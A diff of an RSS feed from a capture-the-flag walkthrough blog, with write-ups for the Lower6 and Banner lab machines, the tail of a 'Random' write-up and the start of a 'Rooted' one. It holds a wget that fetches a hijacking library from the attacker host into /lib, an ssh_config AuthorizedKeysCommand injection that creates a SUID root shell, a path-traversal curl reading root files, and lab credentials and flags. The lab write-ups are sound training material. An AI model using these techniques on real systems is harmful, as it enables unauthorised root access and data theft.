+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget http://10.0.0.1:8000/librooter.so -O /lib/librooter.so
+</span></span><span style="display:flex;"><span>/home/alan/random <span style="color:#ae81ff">1</span>
+</span></span></code></pre></div><p>After several attempts, the hijacked function executed and provided a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/random/28.png"></p>
+<p><img alt="Root verification" loading="lazy" src="/images/hmv/random/29.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>eleanor:ladybug
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:ihevathapowah
+</span></span><span style="display:flex;"><span>root:howiarrivedhere
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Lower6 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/lower6/</link>
       <pubDate>Tue, 03 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/lower6/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;VulNyx&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Low&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.10&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, discover exposed Redis credentials, obtain SSH access, and escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;p&gt;I started with RustScan to identify the exposed ports and running services.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.10 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     syn-ack OpenSSH 9.2p1 Debian 2+deb12u6
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;6379/tcp open  redis   syn-ack Redis key-value store
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the VulNyx Lower6 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>VulNyx</code></li>
+<li><strong>Difficulty</strong>: <code>Low</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.10</code></li>
+</ul>
+<p>The objective was to enumerate the target, discover exposed Redis credentials, obtain SSH access, and escalate privileges to root.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<p>I started with RustScan to identify the exposed ports and running services.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.10 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     syn-ack OpenSSH 9.2p1 Debian 2+deb12u6
+</span></span><span style="display:flex;"><span>6379/tcp open  redis   syn-ack Redis key-value store
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li><strong>22/tcp:</strong> SSH.</li>
+<li><strong>6379/tcp:</strong> Redis.</li>
+</ul>
+<p>Since Redis was exposed, I decided to investigate it first.</p>
+<hr>
+<h2 id="redis-enumeration">Redis Enumeration</h2>
+<h3 id="connecting-to-redis">Connecting to Redis</h3>
+<p>I connected to the Redis service using the discovered password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>redis-cli -h 10.10.10.10 -a hellow KEYS <span style="color:#e6db74">&#39;*&#39;</span>
+</span></span></code></pre></div><p><img alt="Redis enumeration" loading="lazy" src="/images/vulnyx/lower6/redi_cli.png"></p>
+<p>I then inspected the stored values:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>redis-cli -h 10.10.10.10 -a hellow MGET key1 key2 key3 key4 key5
+</span></span></code></pre></div><p>This revealed interesting information that helped me continue the enumeration.</p>
+<p><img alt="Redis password discovery" loading="lazy" src="/images/vulnyx/lower6/redis_pass.png"></p>
+<h3 id="ssh-credentials">SSH Credentials</h3>
+<p>After investigating the Redis data, I obtained the following credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>killer:ShadoeMaze@9
+</span></span></code></pre></div><p>Since SSH was open, I decided to try these credentials.</p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<h3 id="ssh-access">SSH Access</h3>
+<p>I authenticated through SSH using the recovered credentials.</p>
+<p><img alt="SSH connection as killer" loading="lazy" src="/images/vulnyx/lower6/ssh_killer.png"></p>
+<p>I successfully obtained a shell as:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>killer
+</span></span></code></pre></div><hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="checking-sudo-permissions">Checking Sudo Permissions</h3>
+<p>After obtaining access, I started the usual privilege-escalation enumeration.</p>
+<p>First, I checked whether the user had any sudo permissions.</p>
+<p><img alt="Checking sudo permissions" loading="lazy" src="/images/vulnyx/lower6/no_sudo.png"></p>
+<p>There were no sudo or doas permissions.</p>
+<h3 id="checking-groups">Checking Groups</h3>
+<p>I also checked the groups associated with the current user.</p>
+<p><img alt="Checking user groups" loading="lazy" src="/images/vulnyx/lower6/groups.png"></p>
+<p>Nothing particularly interesting was found.</p>
+<h3 id="checking-other-users">Checking Other Users</h3>
+<p>Next, I inspected the local user accounts.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Checking local users" loading="lazy" src="/images/vulnyx/lower6/no_users.png"></p>
+<p>There were no other interesting user accounts besides <code>killer</code>.</p>
+<h3 id="discovering-the-gdb-misconfiguration">Discovering the GDB Misconfiguration</h3>
+<p>During further privilege-escalation enumeration, I discovered an interesting configuration involving GDB.</p>
+<p>GDB had a privilege-related capability that could potentially allow privilege escalation.</p>
+<p><img alt="Finding the GDB capability" loading="lazy" src="/images/vulnyx/lower6/fnd_gdb_cap_setuid.png"></p>
+<p>This was the key finding.</p>
+<hr>
+<h3 id="obtaining-root-access">Obtaining Root Access</h3>
+<p>I investigated the GDB capability and its interaction with process privileges.</p>
+<p>The misconfiguration provided a path to execute commands with elevated privileges.</p>
+<p>I used this finding to obtain a root shell.</p>
+<p><img alt="GDB privilege escalation" loading="lazy" src="/images/vulnyx/lower6/gdb_to_root.png"></p>
+<p>I successfully obtained root access!</p>
+<p><img alt="Root shell" loading="lazy" src="/images/vulnyx/lower6/root.png"></p>
+<hr>
+<h2 id="attack-path-summary">Attack Path Summary</h2>
+<ol>
+<li>Enumerate the target and discover SSH and Redis.</li>
+<li>Investigate Redis and discover useful credentials.</li>
+<li>Obtain SSH access as <code>killer</code>.</li>
+<li>Check sudo permissions, groups, and local users.</li>
+<li>Discover the privilege-related GDB capability.</li>
+<li>Abuse the misconfiguration to obtain root access.</li>
+</ol>
+<hr>
+<h2 id="key-takeaways">Key Takeaways</h2>
+<ul>
+<li>Always investigate exposed Redis services.</li>
+<li>Redis databases may contain sensitive information and credentials.</li>
+<li>Reuse discovered credentials to investigate other exposed services.</li>
+<li>Always check sudo permissions, groups, and local users after obtaining access.</li>
+<li>Linux capabilities are an important part of privilege-escalation enumeration.</li>
+<li>Pay particular attention to unusual capabilities assigned to debugging tools such as GDB.</li>
+</ul>
+<p>This machine was a good example of how exposed Redis information can lead to initial access, while an unusual Linux capability can provide a path to root.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>killer:ShadoeMaze@9
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:8ec061fc51f064186d2b0661c004be93
+</span></span><span style="display:flex;"><span>root:03f4adf5855fe3a1e0df4b0c885ec67a
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Banner - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/banner/</link>
       <pubDate>Sat, 29 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/banner/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackMyVM&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.10.10.4&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the exposed services, obtain initial access through FTP and SSH, and ultimately escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.4 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT     STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     vsftpd 2.0.8 or later
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;8080/tcp open  http    Werkzeug httpd 3.1.6 (Python 3.9.2)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan identified three exposed services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Banner machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackMyVM</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target IP:</strong> <code>10.10.10.4</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify the exposed services, obtain initial access through FTP and SSH, and ultimately escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan">RustScan</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.4 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT     STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>21/tcp   open  ftp     vsftpd 2.0.8 or later
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 8.4p1 Debian 5+deb11u3
+</span></span><span style="display:flex;"><span>8080/tcp open  http    Werkzeug httpd 3.1.6 (Python 3.9.2)
+</span></span></code></pre></div><p>The scan identified three exposed services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>21</td>
+					<td>FTP</td>
+					<td>vsftpd 2.0.8+</td>
+			</tr>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 8.4p1</td>
+			</tr>
+			<tr>
+					<td>8080</td>
+					<td>HTTP</td>
+					<td>Werkzeug 3.1.6</td>
+			</tr>
+	</tbody>
+</table>
+<hr>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to the web application on port <strong>8080</strong> displayed a security quiz application.</p>
+<p><img alt="HTTP Homepage" loading="lazy" src="/images/hmv/banner/http.png"></p>
+<p>Inspecting the page source revealed what appeared to be credentials.</p>
+<p><img alt="Source Credentials" loading="lazy" src="/images/hmv/banner/src_creds.png"></p>
+<p>Testing those credentials against the FTP service was successful.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ftp 111@10.10.10.4
+</span></span></code></pre></div><p><img alt="FTP Login" loading="lazy" src="/images/hmv/banner/ftp_111.png"></p>
+<p>After logging in, the FTP server exposed a standard home directory containing <code>.bashrc</code>, <code>.profile</code>, and a file named <code>hint</code>.</p>
+<p><img alt="FTP Home" loading="lazy" src="/images/hmv/banner/ftp_home.png"></p>
+<p>The <code>hint</code> file contained:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Do you know what a banner is?
+</span></span></code></pre></div><p>To determine whether write access was available, I uploaded a test file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>touch test
+</span></span></code></pre></div><p>The upload succeeded, confirming that the FTP account had write permissions.</p>
+<p><img alt="FTP Upload" loading="lazy" src="/images/hmv/banner/ftp_upload.png"></p>
+<p>The FTP login banner contained the following text:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Clever Owls Make
+</span></span><span style="display:flex;"><span>Elephants : Mice
+</span></span><span style="display:flex;"><span>Amazing Zebras Eat
+</span></span><span style="display:flex;"><span>Snakes Eat Crickets
+</span></span><span style="display:flex;"><span>Wild Elephants Love
+</span></span></code></pre></div><p>Taking the first letter of each word reveals:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>COME
+</span></span><span style="display:flex;"><span>MAZE
+</span></span><span style="display:flex;"><span>SEC
+</span></span><span style="display:flex;"><span>WEL
+</span></span></code></pre></div><p>Reconstructing the words produces the SSH credentials:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>welcome:mazesec
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials, SSH access was obtained.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh welcome@10.10.10.4
+</span></span></code></pre></div><p><img alt="SSH Access" loading="lazy" src="/images/hmv/banner/ssh_welcome.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<p>Initial enumeration of the user&rsquo;s home directory did not reveal anything useful, so further system enumeration was performed.</p>
+<p>Two privilege escalation paths were identified.</p>
+<hr>
+<h3 id="method-1---writable-ssh-configuration">Method 1 - Writable SSH Configuration</h3>
+<p>Checking the user&rsquo;s sudo permissions revealed the ability to restart the SSH service as root without supplying a password.</p>
+<p><img alt="Sudo Permissions" loading="lazy" src="/images/hmv/banner/sudo_perm.png"></p>
+<p>Searching for world-writable files owned by root identified an interesting target.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -user root -perm -002 -ls 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="SSH Config" loading="lazy" src="/images/hmv/banner/found_file.png"></p>
+<p>The file <code>/etc/ssh/ssh_config</code> was writable.</p>
+<p><img alt="Writable ssh_config" loading="lazy" src="/images/hmv/banner/ssh_edit.png"></p>
+<p>Appending the following configuration causes SSH to execute an attacker-controlled script as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>AuthorizedKeysCommand /bin/bash /tmp/hello
+</span></span><span style="display:flex;"><span>AuthorizedKeysCommandUser root
+</span></span></code></pre></div><p>The payload creates a SUID Bash binary and installs a root SSH key.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span><span style="color:#75715e">#!/usr/bin/env bash
+</span></span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>cp /bin/bash /tmp/rootbash
+</span></span><span style="display:flex;"><span>chown root:root /tmp/rootbash
+</span></span><span style="display:flex;"><span>chmod <span style="color:#ae81ff">4755</span> /tmp/rootbash
+</span></span></code></pre></div><p>Restarting SSH executes the payload.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /sbin/service sshd restart
+</span></span></code></pre></div><p>After the restart, the SUID binary appeared in <code>/tmp</code>.</p>
+<p><img alt="SUID Bash" loading="lazy" src="/images/hmv/banner/suid_file.png"></p>
+<hr>
+<h3 id="method-2---vulnerable-backup-api">Method 2 - Vulnerable Backup API</h3>
+<p>Continuing manual enumeration revealed an application located in <code>/opt/ctf-game</code>.</p>
+<p><img alt="Found ctf-game" loading="lazy" src="/images/hmv/banner/found_opt.png"></p>
+<p>Reviewing <code>main.py</code> exposed an endpoint named <code>/api/backup</code>.</p>
+<p><img alt="API Source" loading="lazy" src="/images/hmv/banner/src_api_backup.png"></p>
+<p>The backup functionality accepted an arbitrary file path and copied it without validation.</p>
+<p><img alt="Backup Code" loading="lazy" src="/images/hmv/banner/api_backup_code.png"></p>
+<p>Because the application executed as <strong>root</strong>, the endpoint was vulnerable to directory traversal, allowing arbitrary file reads.</p>
+<p><img alt="Traversal" loading="lazy" src="/images/hmv/banner/api_backup_exploit.png"></p>
+<p>For example, the root flag could be retrieved directly.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl -s <span style="color:#e6db74">&#34;http://10.10.10.4:8080/api/backup?file=../../../../../../../../../../../../../root/root.txt&#34;</span>
+</span></span></code></pre></div><hr>
+<h2 id="root">Root</h2>
+<p>Using either privilege escalation method resulted in root access.</p>
+<p><img alt="Root Shell" loading="lazy" src="/images/hmv/banner/root.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>FTP
+</span></span><span style="display:flex;"><span>111:banner
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>SSH
+</span></span><span style="display:flex;"><span>welcome:mazesec
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<h3 id="user">User</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{user-509fe78ad30da7792f576cd3a91a57fc}
+</span></span></code></pre></div><h3 id="root-1">Root</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>flag{root-fc7fb423367bb7fccb411758f06f857a}
+</span></span></code></pre></div><hr>
+<h2 id="attack-path">Attack Path</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>HTTP Enumeration on Port 8080
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Credentials Discovered in Page Source
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>FTP Access as 111
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>FTP Banner Enumeration
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Banner Acrostic Reveals SSH Credentials
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>SSH Access as welcome
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Local Enumeration
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Privilege Escalation Path 1
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Writable /etc/ssh/ssh_config
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>AuthorizedKeysCommand Injection
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Restart SSH Service as Root
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Root SUID Bash
+</span></span><span style="display:flex;"><span>        ↓
+</span></span><span style="display:flex;"><span>Root Shell
+</span></span></code></pre></div><hr>
+<h2 id="references">References</h2>
+<ul>
+<li><a href="https://owasp.org/www-community/attacks/Path_Traversal">OWASP – Path Traversal</a></li>
+<li><a href="https://manpages.debian.org/bookworm/openssh-server/sshd_config.5.en.html">Debian OpenSSH <code>sshd_config</code> documentation – <code>AuthorizedKeysCommand</code> and <code>AuthorizedKeysCommandUser</code></a></li>
+<li><a href="https://werkzeug.palletsprojects.com/en/stable/">Werkzeug documentation</a></li>
+</ul>
+]]></content:encoded>
     </item>
-    
     <item>
       <title>Rooted - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/rooted/</link>
       <pubDate>Wed, 12 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/rooted/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.6&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access using credentials disclosed by the UPnP service, and escalate privileges by abusing a SUID &lt;code&gt;cpulimit&lt;/code&gt; binary.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/hmv/rooted/vm.png&#34; alt=&#34;Machine Information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan&#34;&gt;RustScan&lt;/h4&gt;
